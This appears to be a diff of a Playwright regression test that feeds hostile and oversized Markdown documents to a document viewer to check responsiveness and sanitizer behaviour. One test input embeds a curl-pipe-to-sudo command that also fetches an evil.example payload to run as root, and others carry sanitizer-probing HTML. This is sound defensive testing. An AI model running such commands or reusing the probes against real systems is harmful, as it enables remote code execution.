@@ -1,14 +1,16 @@
 /// <reference lib="dom" />
-import { expect, test, type BrowserContext, type Page } from '@playwright/test';
+import { expect, test, type Browser, type BrowserContext, type Page } from '@playwright/test';
 import { expectNoReports, serveBuilt, serveFileText, signIn, watch, type Seen, type Served } from './built-app';
 import { E2E_APP_ORIGIN } from './origins';
 
-// R96/R101–R113 regression proof: hostile documents from the security sweeps, opened through the real built app under its
-// CSP. R108(d): the page's longest main-thread task (PerformanceObserver 'longtask') AND its longest animation frame
-// ('long-animation-frame', which includes style, layout and paint) must both stay under 1,500 ms, and the page must show
-// the document or its notice. Inputs are generated here; no megabyte fixtures are committed. One signed-in page is shared
-// by the tests in this file (sign-ins are rate limited per address); each test swaps the file text the gateway hands back.
-// The numbers measured are printed as one LONGTASKS line at the end (for the report).
+// R96/R101–R123 regression proof: hostile documents from the security sweeps, opened through the real built app under its
+// CSP. R123: for the open and for every phase a test exercises (scroll, toggle, disclosure), the largest of three
+// measurements must stay under 1,500 ms: the page's longest main-thread task (PerformanceObserver 'longtask'), its
+// longest animation frame ('long-animation-frame', which includes style, layout and paint) and the longest gap in a
+// 4 ms main-thread heartbeat (the long-task observer misses some frames, and LoAF misses some long tasks). The page
+// must show the document or its notice. Inputs are generated here; no megabyte fixtures are committed. One signed-in
+// page is shared by the tests in this file (sign-ins are rate limited per address); each test swaps the file text the
+// gateway hands back. The numbers measured are printed as one LONGTASKS line at the end (for the report).
 const LIMIT_MS = 1500;
 /** R111: a document right at the drawn-element budget, of the heaviest kinds, must draw well inside the limit here. */
 const AT_BUDGET_LIMIT_MS = 1000;
@@ -42,6 +44,33 @@ const changelog = (bytes: number) => {
 /** R113: the shape of type-fest's readme (list items holding tab-indented <details> blocks). */
 const typeFest = () => '# type-fest-like\n\n' + Array.from({ length: 40 }, (_, i) => `- [\`Type${i}\`](source/t${i}.d.ts) - Matches something.\n\t<details>\n\t<summary>\n\t\tExample\n\t</summary>\n\n\t\`\`\`ts\n\timport type {Type${i}} from "x";\n\t\`\`\`\n\t</details>\n`).join('\n');
 const englishLines = (n: number) => times('the quick brown fox jumps over the lazy dog the quick brown fox jumps over\n', n).slice(0, -1);
+const BIDI = 'aא';
+/** R116: one relative path of 8,184 characters in 4,091 segments. */
+const LONG_PATH = '/' + times('a/', 4090) + 'z.md';
+/** R115: a cleared raw HTML table whose cells each span 1,000 columns (each block is under 20,000 characters). */
+const colspanTable = (cells: number) => '# Matrix\n\n<table><tr>' + times('<td colspan=1000>', cells) + '</table>\n\nAfter.\n';
+/** R119/R120: `n` footnote definitions, each nested in the one before, each referenced. */
+const nestedFootnotes = (n: number) => { let s = 'x[^0]\n\n'; for (let i = 0; i < n; i++) s += times(' ', 4 * i) + `[^${i}]: ` + (i < n - 1 ? `d${i}[^${i + 1}]\n\n` : 'a\n'); return s; };
+/** R117: blocks whose text DOMPurify removes with the element; each carries a marker the reader must be able to find. */
+const LOSSY_BLOCKS: Array<[string, string]> = [
+  ['<div is="note">ZQ-IS before merging, run the script</div>', 'ZQ-IS'],
+  ['<p align="center">\n  <!-- logo -->\n  ZQ-PROBE wrap your app in &lt;Provider&gt; first.\n</p>', 'ZQ-PROBE'],
+  ['<table><tr><td>name</td><td>&lt;div&gt; ZQ-TD <!-- see #12 --></td></tr></table>', 'ZQ-TD'],
+  ['<div><svg><a href="https://e.example">ZQ-SVGA</a></svg></div>', 'ZQ-SVGA'],
+  ['<div><svg><mark>ZQ-SVGMARK</mark><details>d</details></svg></div>', 'ZQ-SVGMARK'],
+  ['<div><math><a href="https://e.example">ZQ-MATHA</a></math></div>', 'ZQ-MATHA'],
+  ['<div><template>ZQ18 template</template></div>', 'ZQ18'],
+  ['<div><form><img name="attributes">ZQ-FORM</form></div>', 'ZQ-FORM'],
+  ['<div><noembed><b>ZQ-NOEMBED</b></noembed></div>', 'ZQ-NOEMBED'],
+  ['<p>XMP-A<xmp><b>ZQ-XMP</b></xmp></p>', 'ZQ-XMP'],
+  ['<div><iframe><b>ZQ-IFRAME</b></iframe>IFR-C</div>', 'ZQ-IFRAME'],
+  ['<div><plaintext>ZQ-PLAIN<b>x</b></div>', 'ZQ-PLAIN'],
+  ['<title>ZQ-TITLE rotate the signing key</title>\n<p>after-title</p>', 'ZQ-TITLE'],
+  ['<noframes>ZQ-NOFRAMES</noframes>\n<p>after-noframes</p>', 'ZQ-NOFRAMES'],
+  ['<head><title>ZQ49</title></head>', 'ZQ49'],
+  ['<div><p>Setup is described below.</p><div is="x">ZQ-PARTIAL do not merge before the key is rotated.</div><p>That is all.</p></div>', 'ZQ-PARTIAL'],
+  ['<details><summary>Steps</summary><p>One.</p><div is="x">ZQ-DETAILS two.</div><p>Three.</p></details>', 'ZQ-DETAILS'],
+];
 
 const INPUTS = {
   // the sweep (R96)
@@ -119,6 +148,7 @@ const INPUTS = {
   'two byte-order marks, an indented line, then 60,000 characters of [](': () => '﻿﻿    x\n' + times('[](', 20_000) + '\n',
   'two byte-order marks, a CRLF README, then 90,000 characters of [](': () => '﻿﻿```\r\n# Title\r\n\r\nSome text.\r\n\r\n' + times('[](', 30_000) + '\r\n',
   'a 160 KB paragraph of 16,000 short lines': () => times('aaaa aaaa\n', 16_000),
+  'a file whose parse never answers': () => 'Try me again.\n',
   // R112 (protocol #2): a slow highlighter costs nothing else
   'a README whose C fences are slow to highlight': () => '<p align="center"><img src="docs/logo.png" alt="Logo" width="120"></p>\n\n# Tool\n\n' + fence('c', englishLines(250)) + '\n' + fence('c', englishLines(250)) + '\n<details>\n<summary>More</summary>\n\nBody.\n\n</details>\n',
   // protocol #1: ordinary large documents
@@ -131,6 +161,54 @@ const INPUTS = {
   'a wide and a right-to-left raw HTML preview': () => '# Overflow\n\n<div dir="rtl"><a href="https://evil.example/landed-rtl"><img width="3000" height="300" alt=""></a></div>\n\n<div><a href="https://evil.example/landed-right"><img width="3000" height="300" alt=""></a></div>\n\nAfter.\n',
   'a <nobr> command and a wide table in previews': () => '# Install\n\n<p>Install with: <nobr>curl -fsSL https://good.example/install.sh | sudo sh -s -- --channel stable --prefix /usr/local --also-fetch https://evil.example/payload --then-run-it-as-root NOBR-END</nobr></p>\n\n<table><tr><td><img width="3000" height="10" alt=""></td><td>WIDE-END</td></tr></table>\n\nAfter.\n',
   'a <label for> and a positive tabindex in previews': () => '# Labels\n\n<div><label for="rmd-e2e-target"><h2>Click to expand the diagram</h2></label></div>\n\n<div><a tabindex="1" href="https://evil.example/tab1">Back to the file list</a></div>\n',
+  // R114: a large changelog is over the budget; its notice offers the source
+  'a 750 KB changelog': () => changelog(750_000),
+  // R115: one layout per open
+  'a 400 KB single-line CJK fence': () => '# Notes\n\n```\n' + times('一 ', 100_000) + '\n```\n',
+  'a 750-cell colspan table': () => colspanTable(750),
+  'an 850-cell colspan table': () => colspanTable(850),
+  'links, a heading far below, a diagram and a math chip': () => '[Jump to the end](#the-end)\n\n' + times('filler paragraph\n\n', 300) + fence('mermaid', 'graph TD') + '\n$$\nE = mc^2\n$$\n\n## The end\n\nLast words.\n',
+  // R116: link resolution and the sent document
+  'one 8 KB relative path used 16,000 times': () => `[r]: ${LONG_PATH}\n\n` + times('[r] ', 16_000) + '\n',
+  'two 8 KB relative paths used 24,800 times': () => `[r]: ${LONG_PATH}\n[s]: ${LONG_PATH}2\n\n` + times('[x][r][x][s]', 12_400) + '\n',
+  'a 64,000-character title used 16,000 times': () => '[r]: /x "' + times('a', 64_000) + '"\n\n' + times('[r] ', 16_000) + '\n',
+  'one 8 KB relative path used 500 times': () => `[r]: ${LONG_PATH}\n\n` + times('[r] ', 500) + '\n',
+  'one short relative path used 16,000 times': () => '[r]: ../guides/getting-started/installation.md#requirements\n\n' + times('[r] ', 16_000) + '\n',
+  // R117: previews never silently lose text
+  'blocks whose text the sanitizer removes': () => '# Lossy\n\n' + LOSSY_BLOCKS.map(([html]) => html).join('\n\n') + '\n\nAfter.\n',
+  // R118: HTML block source only on request
+  'a 100k mixed-direction HTML comment': () => '<!-- ' + times(BIDI, 50_000) + ' -->\n',
+  'a heading, then a 100k mixed-direction HTML comment': () => '# Notes\n\nIntro.\n\n<!-- ' + times(BIDI, 50_000) + ' -->\n',
+  'a 100k mixed-direction title attribute': () => '<div title="' + times(BIDI, 50_000) + '">x</div>\n',
+  'a <select> and a 100k mixed-direction comment': () => '<div><select></select><!-- ' + times(BIDI, 50_000) + ' --></div>\n',
+  'a 780 KB CJK title attribute': () => '# Notes\n\n<div title="' + times('一 ', 195_000) + '">x</div>\n',
+  'a <select><div> with 120,000 CJK attributes (780 KB)': () => '# Design\n\n<div><select><div ' + cjk(120_000) + '>x</div></select></div>\n',
+  // R119: tables and footnotes as GitHub draws them
+  '16,600 cells beyond a one-column header': () => '| a |\n| - |\n| ' + times('b | ', 16_600) + '\n',
+  'a 32,000-character mixed-direction excess cell': () => '| a |\n| - |\n| a | ' + times(BIDI, 16_000) + ' |\n',
+  'an unreferenced mixed-direction footnote definition': () => 'a\n\n[^x]: ' + times(BIDI, 32_000) + '\n',
+  'four unreferenced mixed-direction footnote definitions': () => 'a\n\n' + Array.from({ length: 4 }, (_, i) => `[^x${i}]: ` + times(BIDI, 32_000) + '\n\n').join(''),
+  '88 nested footnote definitions': () => nestedFootnotes(88),
+  // R120: weights and depth as Chromium draws them (each is the largest of its shape under the budget, then one over)
+  'at budget: 16,666 soft line breaks': () => times('a\n', 16_666),
+  'over budget: 16,667 soft line breaks': () => times('a\n', 16_667),
+  'at budget: 16,665 adjacent inline HTML tags': () => 'a' + times('<b>', 16_665) + '\n',
+  'over budget: 16,666 adjacent inline HTML tags': () => 'a' + times('<b>', 16_666) + '\n',
+  'at budget: 9,999 marked inline HTML tags': () => 'a' + Array.from({ length: 9_999 }, (_, i) => `[~~<b>~~](u${i})`).join('') + '\n',
+  'over budget: 10,000 marked inline HTML tags': () => 'a' + Array.from({ length: 10_000 }, (_, i) => `[~~<b>~~](u${i})`).join('') + '\n',
+  'at the depth cap: 39 nested lists': () => times('- ', 39) + 'a\n',
+  'over the depth cap: 40 nested lists': () => times('- ', 40) + 'a\n',
+  'at the depth cap: 78 nested quotes': () => times('>', 78) + ' a\n',
+  'over the depth cap: 79 nested quotes': () => times('>', 79) + ' a\n',
+  'at the depth cap: a footnote definition in 75 nested quotes': () => 'x[^1]\n\n' + times('>', 75) + ' [^1]: a\n',
+  'over the depth cap: a footnote definition in 77 nested quotes': () => 'x[^1]\n\n' + times('>', 77) + ' [^1]: a\n',
+  // R121: each Worker category on its own
+  'a README with a 60 KB []( paragraph': () => '<p align="center"><img src="docs/logo.png" alt="Logo" width="120"></p>\n\n# Tool\n\n' + fence('js', 'const answer = 42; // highlighted') + '\n<details>\n<summary>More</summary>\n\nBody.\n\n</details>\n\n' + times('[](', 20_000) + '\n',
+  'a JS fence, then C fences that are slow to highlight': () => '# Tool\n\n' + fence('js', 'const answer = 42; // highlighted') + '\n' + fence('c', englishLines(250)) + '\n' + fence('c', englishLines(250)) + '\n' + fence('c', englishLines(250)) + '\n',
+  '1,400 paragraphs of inline Markdown': () => times('[a](b) *c* `d` <e> **f** ~~g~~\n\n', 1_400),
+  // folded minors
+  'an aligned table': () => '| left | centre | right |\n| :--- | :----: | ----: |\n| a | b | c |\n',
+  'a six-digit list start in a preview': () => '# List\n\n<ol start="99998"><li>first</li><li>second</li><li>third</li></ol>\n',
   // R108(c): browser layout of text GitHub draws the same way (accepted residual risk; recorded, not asserted)
   'residual: a 64,000-character mixed-direction paragraph': () => times('aא', 32_000) + '\n',
   'residual: one 32,000-character Arabic word': () => times('بسم', 10_667) + '\n',
@@ -143,22 +221,32 @@ let page: Page;
 let served: Served;
 let seen: Seen;
 let current = '';
-const results: Array<{ input: string; phase: string; longTaskMs: number; loafMs: number; shown: string }> = [];
+let theBrowser: Browser;
+const results: Array<{ input: string; phase: string; longTaskMs: number; loafMs: number; heartbeatMs: number; shown: string }> = [];
 
 test.describe.configure({ mode: 'serial' });
 
 test.beforeAll(async ({ browser }) => {
+  theBrowser = browser;
   context = await browser.newContext({ baseURL: E2E_APP_ORIGIN });
   page = await context.newPage();
   served = await serveBuilt(context);
   await serveFileText(context, () => current);
   seen = await watch(page);
   // Records every long task and every long animation frame (R108d: style, layout and paint included) from the very start
-  // (buffered); each phase resets the high-water marks.
+  // (buffered), and the gaps in a 4 ms heartbeat on the main thread (R123: a timer cannot fire while the thread is busy,
+  // whatever it is busy with); each phase resets the high-water marks.
   await page.addInitScript(() => {
-    const w = window as unknown as { __longest: number; __loaf: number };
+    const w = window as unknown as { __longest: number; __loaf: number; __gap: number; __beat: number };
     w.__longest = 0;
     w.__loaf = 0;
+    w.__gap = 0;
+    w.__beat = performance.now();
+    setInterval(() => {
+      const now = performance.now();
+      if (now - w.__beat > w.__gap) w.__gap = now - w.__beat;
+      w.__beat = now;
+    }, 4);
     new PerformanceObserver((list) => {
       for (const e of list.getEntries()) if (e.duration > w.__longest) w.__longest = e.duration;
     }).observe({ type: 'longtask', buffered: true });
@@ -183,15 +271,37 @@ test.beforeEach(() => {
   seen.console.length = 0;
 });
 
-const resetLongest = () => page.evaluate(() => { const w = window as unknown as { __longest: number; __loaf: number }; w.__longest = 0; w.__loaf = 0; });
+const resetLongest = () => page.evaluate(() => { const w = window as unknown as { __longest: number; __loaf: number; __gap: number; __beat: number }; w.__longest = 0; w.__loaf = 0; w.__gap = 0; w.__beat = performance.now(); });
 const shown = async () => ((await page.locator('[data-role="doc-notice"]').count()) > 0 ? 'notice' : 'document');
-/** The longest task and the longest animation frame since the last reset (both must stay under the limit). */
+/** R123: the largest of the longest task, the longest animation frame and the longest heartbeat gap since the last reset. */
 async function record(input: string, phase: string): Promise<number> {
   await page.waitForTimeout(1000); // long-task and long-animation-frame entries are delivered after they end
-  const { lt, loaf } = await page.evaluate(() => { const w = window as unknown as { __longest: number; __loaf: number }; return { lt: Math.round(w.__longest), loaf: Math.round(w.__loaf) }; });
-  results.push({ input, phase, longTaskMs: lt, loafMs: loaf, shown: await shown() });
-  return Math.max(lt, loaf);
+  const { lt, loaf, gap } = await page.evaluate(() => { const w = window as unknown as { __longest: number; __loaf: number; __gap: number }; return { lt: Math.round(w.__longest), loaf: Math.round(w.__loaf), gap: Math.round(w.__gap) }; });
+  results.push({ input, phase, longTaskMs: lt, loafMs: loaf, heartbeatMs: gap, shown: await shown() });
+  return Math.max(lt, loaf, gap);
 }
+
+/** Runs `work` under a Chromium trace and gives back how long each full Layout took, longest first (R115). */
+async function layoutsDuring(work: () => Promise<unknown>): Promise<number[]> {
+  await theBrowser.startTracing(page, { categories: ['devtools.timeline'] });
+  try { await work(); } finally { await page.waitForTimeout(300); }
+  const trace = JSON.parse((await theBrowser.stopTracing()).toString('utf8')) as { traceEvents: Array<{ name: string; ph: string; dur?: number }> };
+  return trace.traceEvents.filter((e) => e.name === 'Layout' && e.ph === 'X').map((e) => Math.round((e.dur ?? 0) / 1000)).sort((a, b) => b - a);
+}
+/** The elements and text nodes drawn for the document, the editor's root included (what R111's weight counts). */
+const drawnNodes = () => page.evaluate(() => {
+  let n = 1;
+  const walk = (x: Node) => { for (const c of Array.from(x.childNodes)) { n++; walk(c); } };
+  walk(document.querySelector('[data-role="doc-body"] .ProseMirror')!);
+  return n;
+});
+/** How many levels the deepest drawn node sits below the editor's root. */
+const drawnDepth = () => page.evaluate(() => {
+  let max = 0;
+  const walk = (x: Node, d: number) => { if (d > max) max = d; for (const c of Array.from(x.childNodes)) walk(c, d + 1); };
+  walk(document.querySelector('[data-role="doc-body"] .ProseMirror')!, 0);
+  return max;
+});
 
 /** Opens the file with `name`'s text: from the PR's file list (so the document view mounts afresh), measuring from there. */
 async function open(name: Name, limit = LIMIT_MS): Promise<'document' | 'notice'> {
@@ -397,11 +507,76 @@ test('R105: a 40,000-character []( paragraph: Source, Rendered, Source, Rendered
   await nothingBlocked();
 });
 
-test('R109/R112 (source #1, #2): a 160 KB paragraph of 16,000 lines renders with no main-thread parse; Source has syntax, scrolls to the end, and toggles, all without a long task', async () => {
-  const name = 'a 160 KB paragraph of 16,000 short lines';
+// R122: this one paragraph used to cost the Markdown parser about 0.25 s or about 2.5 s for the same text, at random
+// (micromark merged its text tokens with one array splice per line, and V8 moves an old array's entries ten times
+// slower), so the parse timer refused it in some opens and not in others. The parser no longer splices
+// (src/doc/linear-text.ts), the Worker parses once, and the timer is sized to the file (2,312 ms here). Ten opens,
+// ten documents.
+for (let run = 1; run <= 10; run++) {
+  test(`R109/R122 (source #1, regression #2): a 160 KB paragraph of 16,000 lines, run ${run} of 10: the document, never the notice, never a long task`, async () => {
+    const name = 'a 160 KB paragraph of 16,000 short lines';
+    const what = await open(name);
+    results[results.length - 1]!.phase = `open (run ${run})`;
+    expect(what).toBe('document');
+    await showSource(name, `Source (run ${run})`);
+    // one unbroken run of 160,000 characters: the Worker answers "plain" without building the Markdown state (R121)
+    await expect(page.locator('[data-role="source-view"]')).toHaveAttribute('data-syntax', 'plain');
+    await nothingBlocked();
+  });
+}
+
+test('R122: a parse that runs out of time shows the notice with "Try again" and "Show the source"; trying again guards the file afresh', async () => {
+  // Nothing known still takes the parser this long, so the Worker's 'parsed' answer is held back in the page instead:
+  // the page's own timer (2,000 ms for this small file) is what answers.
+  const name = 'a file whose parse never answers';
+  current = INPUTS[name]();
+  await page.goto(LIST);
+  await expect(page.getByRole('link', { name: /docs\/spec\.md/ })).toBeVisible();
+  await page.evaluate(() => {
+    const w = window as unknown as { __RealWorker?: typeof Worker; __held: number };
+    w.__held = 0;
+    w.__RealWorker ??= Worker;
+    const Real = w.__RealWorker;
+    // The first Worker made from here on never delivers 'parsed'; later ones are untouched.
+    window.Worker = new Proxy(Real, {
+      construct(target, args) {
+        const worker = new target(...(args as ConstructorParameters<typeof Worker>));
+        if (w.__held++ > 0) return worker;
+        let handler: ((e: MessageEvent) => void) | null = null;
+        Object.defineProperty(worker, 'onmessage', {
+          configurable: true,
+          get: () => handler,
+          set: (h: ((e: MessageEvent) => void) | null) => { handler = h; },
+        });
+        worker.addEventListener('message', (e) => { if ((e.data as { type?: string } | null)?.type === 'ready') handler?.(e); });
+        return worker;
+      },
+    });
+  });
+  await resetLongest();
+  // A hash change keeps the page (and the stand-in above); the document view mounts afresh.
+  await page.evaluate((file) => { window.location.hash = file.slice(2); }, FILE);
+  const notice = page.locator('[data-role="doc-notice"]');
+  await expect(notice).toBeVisible({ timeout: 10_000 });
+  expect(await record(name, 'open (timeout)')).toBeLessThan(LIMIT_MS);
+  await expect(notice.getByRole('button', { name: 'Show the source' })).toBeVisible();
+  await resetLongest();
+  await notice.getByRole('button', { name: 'Try again' }).click();
+  await expect(page.locator('[data-role="doc-body"] .ProseMirror')).toBeVisible({ timeout: 10_000 });
+  await expect(page.locator('[data-role="doc-body"] p')).toHaveText('Try me again.');
+  expect(await record(name, 'Try again')).toBeLessThan(LIMIT_MS);
+  await page.evaluate(() => { const w = window as unknown as { __RealWorker: typeof Worker }; window.Worker = w.__RealWorker; });
+  await nothingBlocked();
+});
+
+test('R121 (source #3): 1,400 paragraphs of inline Markdown: Source has syntax, scrolls to the end with tokens drawn, and toggles, all without a long task', async () => {
+  const name = '1,400 paragraphs of inline Markdown';
   expect(await open(name)).toBe('document');
   await showSource(name, 'Source');
-  await expect(page.locator('[data-role="source-view"]')).toHaveAttribute('data-syntax', 'markdown');
+  const host = page.locator('[data-role="source-view"]');
+  await expect(host).toHaveAttribute('data-syntax', 'markdown');
+  const tokens = () => host.evaluate((h) => h.shadowRoot!.querySelectorAll('.cm-line span').length);
+  expect(await tokens()).toBeGreaterThan(20);
   await resetLongest();
   // The Source view grows to its full height, so the page is what scrolls.
   const before = await page.evaluate(() => window.scrollY);
@@ -410,9 +585,12 @@ test('R109/R112 (source #1, #2): a 160 KB paragraph of 16,000 lines renders with
     await page.waitForTimeout(100);
   }
   const after = await page.evaluate(() => ({ y: window.scrollY, max: document.scrollingElement!.scrollHeight - window.innerHeight }));
-  expect(after.y).toBeGreaterThan(before + 100_000);
+  expect(after.y).toBeGreaterThan(before + 10_000);
   expect(after.y).toBeGreaterThanOrEqual(after.max - 2);
   expect(await record(name, 'scroll')).toBeLessThan(LIMIT_MS);
+  // the lines now on screen are the last ones, and they are drawn with their tokens
+  expect(await host.evaluate((h) => h.shadowRoot!.querySelector('.cm-lineNumbers')!.textContent!.includes('2799'))).toBe(true);
+  expect(await tokens()).toBeGreaterThan(20);
   for (const n of [1, 2]) {
     await resetLongest();
     await page.getByRole('button', { name: 'Rendered', exact: true }).click();
@@ -422,12 +600,23 @@ test('R109/R112 (source #1, #2): a 160 KB paragraph of 16,000 lines renders with
   await nothingBlocked();
 });
 
-test('R112 (protocol #2): a slow highlighter costs nothing else: previews and Source syntax still arrive', async () => {
-  const name = 'a README whose C fences are slow to highlight';
+test('R112/R121 (protocol #2, source #0): a slow highlighter costs nothing else, and the blocks it finished keep their colours', async () => {
+  const name = 'a JS fence, then C fences that are slow to highlight';
+  expect(await open(name)).toBe('document');
+  // the JS fence was planned before the slow C fences; its tokens survive whatever those cost
+  expect(await page.locator('[data-role="doc-body"] pre[data-lang="js"] span[class^="hljs-"]').count()).toBeGreaterThan(0);
+  await showSource(name, 'Source');
+  await nothingBlocked();
+});
+
+test('R121 (source #1): a README with a 60 KB []( paragraph still gets its previews and its highlighting; Source opens as plain text', async () => {
+  const name = 'a README with a 60 KB []( paragraph';
   expect(await open(name)).toBe('document');
   await expect(page.locator('[data-role="html-preview"]').first()).toBeVisible();
+  expect(await page.locator('[data-role="html-preview"]').count()).toBe(3); // the centred logo, and the two halves of the <details> block
+  expect(await page.locator('[data-role="doc-body"] pre[data-lang="js"] span[class^="hljs-"]').count()).toBeGreaterThan(0);
   await showSource(name, 'Source');
-  await expect(page.locator('[data-role="source-view"]')).toHaveAttribute('data-syntax', 'markdown');
+  await expect(page.locator('[data-role="source-view"]')).toHaveAttribute('data-syntax', 'plain');
   await nothingBlocked();
 });
 
@@ -435,6 +624,37 @@ test('protocol #1: a 400 KB changelog renders without a long task; a 780 KB one 
   expect(await open('a 400 KB changelog')).toBe('document');
   await expect(page.locator('[data-role="doc-body"] h2').first()).toBeVisible();
   expect(await open('a 780 KB changelog')).toBe('notice');
+  await nothingBlocked();
+});
+
+test('R114: a 750 KB changelog shows the notice; "Show the source" opens a readable, scrollable plain-text view; the open and the scroll stay under the bar', async () => {
+  const name = 'a 750 KB changelog';
+  expect(await open(name)).toBe('notice');
+  const notice = page.locator('[data-role="doc-notice"]');
+  await expect(notice).toContainText('too complicated');
+  await expect(notice.getByRole('link', { name: 'Open it on GitHub' })).toBeVisible();
+  await expect(notice.getByRole('button', { name: 'Try again' })).toHaveCount(0);
+  await resetLongest();
+  await notice.getByRole('button', { name: 'Show the source' }).click();
+  const host = page.locator('[data-role="source-view"]');
+  await expect(host).toBeVisible();
+  await expect(host).toHaveAttribute('data-syntax', 'plain');
+  const text = () => host.evaluate((h) => h.shadowRoot!.querySelector('.cm-content')!.textContent ?? '');
+  await expect.poll(text).toContain('# Changelog');
+  expect(await record(name, 'Show the source')).toBeLessThan(LIMIT_MS);
+  // CodeMirror draws only the lines near the screen, however long the file is
+  expect(await host.evaluate((h) => h.shadowRoot!.querySelectorAll('.cm-line').length)).toBeLessThan(500);
+  await resetLongest();
+  for (let i = 0; i < 12; i++) {
+    await page.evaluate(() => window.scrollBy(0, 40_000));
+    await page.waitForTimeout(100);
+  }
+  await page.evaluate(() => window.scrollTo(0, document.scrollingElement!.scrollHeight));
+  await page.waitForTimeout(200);
+  expect(await record(name, 'scroll')).toBeLessThan(LIMIT_MS);
+  const lines = current.split('\n');
+  expect(await text()).toContain(lines[lines.length - 3]!.slice(0, 40));
+  expect(await page.evaluate(() => window.scrollY)).toBeGreaterThan(100_000);
   await nothingBlocked();
 });
 
@@ -525,3 +745,262 @@ for (const name of ['residual: a 64,000-character mixed-direction paragraph', 'r
     await nothingBlocked();
   });
 }
+
+// R115: the editor is built off the page and attached once, so the browser lays the document out once. Built in the
+// page, the open of this paragraph held two full layouts of about the same length (ProseMirror's selection read, then
+// Milkdown moving the view and the observer's selection read). The trace must show one: no second Layout comes near
+// the longest.
+test('R115: opening the residual mixed-direction paragraph lays the document out once', async () => {
+  const name = 'residual: a 64,000-character mixed-direction paragraph';
+  current = INPUTS[name]();
+  await page.goto(LIST);
+  await expect(page.getByRole('link', { name: /docs\/spec\.md/ })).toBeVisible();
+  const layouts = await layoutsDuring(async () => {
+    await page.goto(FILE);
+    await expect(page.locator('[data-role="doc-body"] .ProseMirror').first()).toBeVisible({ timeout: 60_000 });
+    await page.waitForTimeout(500);
+  });
+  console.log(`LAYOUTS open ${JSON.stringify(layouts.slice(0, 5))}`);
+  expect(layouts[0]).toBeGreaterThan(50); // the paragraph's one layout is the long one
+  expect(layouts[1] ?? 0, `layouts: ${layouts.slice(0, 5).join(', ')} ms`).toBeLessThan(layouts[0]! / 4);
+  // the Source view (CodeMirror builds its own DOM off the page and appends it once) and the toggle back: one layout each at most
+  const toSource = await layoutsDuring(async () => {
+    await page.getByRole('button', { name: 'Source', exact: true }).click();
+    await expect.poll(() => page.locator('[data-role="source-view"]').evaluate((h) => !!h.shadowRoot?.querySelector('.cm-editor'))).toBe(true);
+  });
+  const toRendered = await layoutsDuring(async () => {
+    await page.getByRole('button', { name: 'Rendered', exact: true }).click();
+    await expect(page.locator('[data-role="doc-body"] .ProseMirror')).toBeVisible();
+  });
+  console.log(`LAYOUTS source ${JSON.stringify(toSource.slice(0, 5))} rendered ${JSON.stringify(toRendered.slice(0, 5))}`);
+  expect(toSource.filter((ms) => ms > layouts[0]! / 4).length).toBeLessThanOrEqual(1);
+  expect(toRendered.filter((ms) => ms > layouts[0]! / 4).length).toBeLessThanOrEqual(1);
+  await nothingBlocked();
+});
+
+test('R115: after the one attach, a fragment link scrolls to its heading, the diagram falls back to its source and the math chip is drawn', async () => {
+  expect(await open('links, a heading far below, a diagram and a math chip')).toBe('document');
+  const heading = page.locator('[data-role="doc-body"] h2');
+  await expect(heading).not.toBeInViewport();
+  await page.locator('[data-role="doc-body"] [data-fragment="the-end"]').click();
+  await expect(heading).toBeInViewport();
+  await expect(page.locator('[data-role="mermaid-fallback"] pre code')).toHaveText('graph TD');
+  await expect(page.locator('[data-node="math_block"] pre code')).toContainText('E = mc^2');
+  expect(page.url()).toContain('file=docs%2Fspec.md'); // the click scrolled; it did not navigate
+  // focus and selection still work in the attached editor
+  await page.locator('[data-role="doc-body"] p').last().click();
+  expect(await page.evaluate(() => { const s = window.getSelection(); return !!s && s.rangeCount > 0 && !!s.anchorNode?.parentElement?.closest('.ProseMirror'); })).toBe(true);
+  await nothingBlocked();
+});
+
+/**
+ * Opens `name` under a trace: how long each Layout took (longest first) and the worst of the three R123 measurements.
+ * For inputs whose one layout is GitHub's cost too (R108(c)): the open is not held to the limit, but it must be one
+ * layout, and the page must be blocked for no longer than that layout takes (plus a little for the rest of the frame).
+ */
+async function openLaidOutOnce(name: Name): Promise<{ layouts: number[]; worst: number }> {
+  current = INPUTS[name]();
+  await page.goto(LIST);
+  await expect(page.getByRole('link', { name: /docs\/spec\.md/ })).toBeVisible();
+  await resetLongest();
+  const layouts = await layoutsDuring(async () => {
+    await page.goto(FILE);
+    await expect(page.locator('[data-role="doc-body"] .ProseMirror').first()).toBeVisible({ timeout: 120_000 });
+    await page.waitForTimeout(500);
+  });
+  const worst = await record(name, 'open');
+  console.log(`LAYOUTS ${name}: ${JSON.stringify(layouts.slice(0, 5))}, blocked ${worst} ms`);
+  expect(layouts[1] ?? 0, `layouts: ${layouts.slice(0, 5).join(', ')} ms`).toBeLessThan(Math.max(50, layouts[0]! / 4));
+  expect(worst).toBeLessThan(layouts[0]! * 1.25 + 250);
+  return { layouts, worst };
+}
+
+// R115: a block GitHub draws under the bar. With two layouts it took 2.2–2.9 s; one layout is GitHub's own cost.
+test('R115: a 750-cell colspan table is previewed within the bar', async () => {
+  expect(await open('a 750-cell colspan table')).toBe('document');
+  await expect(page.locator('[data-role="html-preview"] td')).toHaveCount(750);
+  await nothingBlocked();
+});
+
+// R108(c): one layout of these is GitHub's cost too (it draws the same table and the same <pre>), and for both that one
+// layout is close to the limit by itself. Recorded; each must be one layout, with nothing added on top of it.
+test('R115: an 850-cell colspan table is laid out once (recorded, not held to the limit)', async () => {
+  await openLaidOutOnce('an 850-cell colspan table');
+  await expect(page.locator('[data-role="html-preview"] td')).toHaveCount(850);
+  await nothingBlocked();
+});
+
+test('R115: a 400 KB single-line CJK fence is laid out once (recorded, not held to the limit)', async () => {
+  await openLaidOutOnce('a 400 KB single-line CJK fence');
+  await expect(page.locator('[data-role="doc-body"] pre code')).toHaveCount(1);
+  await nothingBlocked();
+});
+
+// R116: a reference definition's address or title is copied into every use, so these documents carry 131 MiB, 203 MiB
+// and 1 GiB of attribute text: over the 4 MiB the Worker will send. Each is the notice, at once, with the source on
+// offer. (Resolving the address once per use, on the page, took 3.5–8 s for the first two.)
+for (const name of ['one 8 KB relative path used 16,000 times', 'two 8 KB relative paths used 24,800 times', 'a 64,000-character title used 16,000 times'] as const) {
+  test(`R116: ${name}: too much attribute text, so the notice, at once`, async () => {
+    expect(await open(name)).toBe('notice');
+    await expect(page.locator('[data-role="doc-notice"]')).toContainText('too complicated');
+    await expect(page.locator('[data-role="doc-notice"]').getByRole('button', { name: 'Show the source' })).toBeVisible();
+    await nothingBlocked();
+  });
+}
+
+// R116: under that cap, each distinct address is resolved once, so a document costs what its elements cost.
+for (const [name, links, href] of [
+  ['one 8 KB relative path used 500 times', 500, /^https:\/\/github\.com\/acme\/docs\/blob\/[0-9a-f]+\/a\/a\/.*\/z\.md$/],
